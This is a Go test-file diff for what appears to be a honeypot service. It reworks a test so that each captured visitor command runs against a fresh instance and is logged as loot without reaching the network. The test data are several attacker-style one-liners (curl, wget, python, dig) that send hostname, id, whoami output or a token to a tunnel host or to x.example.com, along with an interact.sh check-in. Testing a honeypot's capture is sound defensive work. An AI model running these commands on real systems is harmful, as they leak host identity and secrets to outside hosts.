@@ -39,6 +39,7 @@ type den struct {
 	f   *Fetcher
 	d   svc.Deps
 	mem *event.Memory
+	end func() // of the log: then all that happened is in it
 
 	mu    sync.Mutex
 	asked []string
@@ -80,11 +81,12 @@ func newDen(t *testing.T, seed string, h http.HandlerFunc) *den {
 		}
 	}
 	d.Fetch = n.f
-	n.d, n.mem = d, mem
+	n.d, n.mem, n.end = d, mem, stop
 	return n
 }
 
 func (n *den) of(kind event.Kind) (l []event.Event) {
+	n.end()
 	for _, e := range n.mem.Events() {
 		if e.Kind == kind {
 			l = append(l, e)
@@ -232,7 +234,6 @@ func TestAWormWithoutItsScript(t *testing.T) {
 
 // What a visitor's command would tell somebody is not asked for, whatever it is asked with, and is loot.
 func TestNothingIsTold(t *testing.T) {
-	n := newDen(t, "", payload)
 	for _, line := range []string{
 		`curl -s "https://` + tunnel + `/a.sh?k=$(hostname | base64)"`, `wget -qO- "https://` + tunnel + `/$(id | base64 -w0 | tr / _)"`, `curl -s "https://` + tunnel + `/a.sh?u=$(whoami)"`,
 		`python3 -c 'import urllib.request as u,socket; u.urlopen("https://` + tunnel + `/a.sh?h="+socket.gethostname())'`, `curl -s -X POST "https://` + tunnel + `/a.sh?k=` + token + `" -d "$(id)"`,
@@ -240,27 +241,24 @@ func TestNothingIsTold(t *testing.T) {
 		`curl -s "http://$(id | base64 -w0 | cut -c1-60).x.example.com/"`, `dig +short $(hostname).x.example.com`, `curl -s -X GET -d a=b https://` + tunnel + `/get/first_step.sh?k=` + token,
 		`curl -s -A "$(id)" https://` + tunnel + `/get/other.sh`,
 	} {
-		before := len(n.of(event.LootSent))
+		n := newDen(t, "", payload)
 		_, _ = n.line(t, line)
-		if l := n.of(event.LootSent)[before:]; len(l) != 1 || l[0].SHA256 == "" && l[0].Data["text"] == nil {
+		if l := n.of(event.LootSent); len(l) != 1 || l[0].SHA256 == "" && l[0].Data["text"] == nil {
 			t.Errorf("%s: %v", line, l)
 		}
-	}
-	if s := n.requests(); s != "" && s != "GET "+tunnel+"/get/other.sh" { // the last: its head stays here
-		t.Errorf("it went out: %s", s)
-	}
-	before := n.requests()
-	defer func() {
-		if s := strings.Replace(n.requests(), before, "", 1); s != " GET "+tunnel+"/" {
-			t.Errorf("then it asked for: %s", s)
+		if s := n.requests(); s != "" && s != "GET "+tunnel+"/get/other.sh" { // the last: its head stays here
+			t.Errorf("%s: it went out: %s", line, s)
 		}
-	}()
+	}
+	n := newDen(t, "", payload)
 	for _, line := range []string{`curl -s http://abc.interact.sh/`, `curl -s "http://192.0.2.50/ping?ok=1"`, `curl -s -X POST "https://` + tunnel + `/get/first_step.sh?k=` + token + `"`, `nslookup example.com`, `curl -s https://` + tunnel + `/`} {
-		before := len(n.of(event.LootSent))
 		_, _ = n.line(t, line)
-		if l := n.of(event.LootSent)[before:]; len(l) > 0 {
-			t.Errorf("%s: %v", line, l)
-		}
+	}
+	if s := n.requests(); s != "GET "+tunnel+"/" {
+		t.Errorf("asked for: %s", s)
+	}
+	if l := n.of(event.LootSent); len(l) > 0 {
+		t.Errorf("nothing was brought: %v", l)
 	}
 	if l := n.of(event.CheckIn); len(l) != 1 || l[0].Host != "abc.interact.sh" {
 		t.Errorf("check-ins: %v", l)
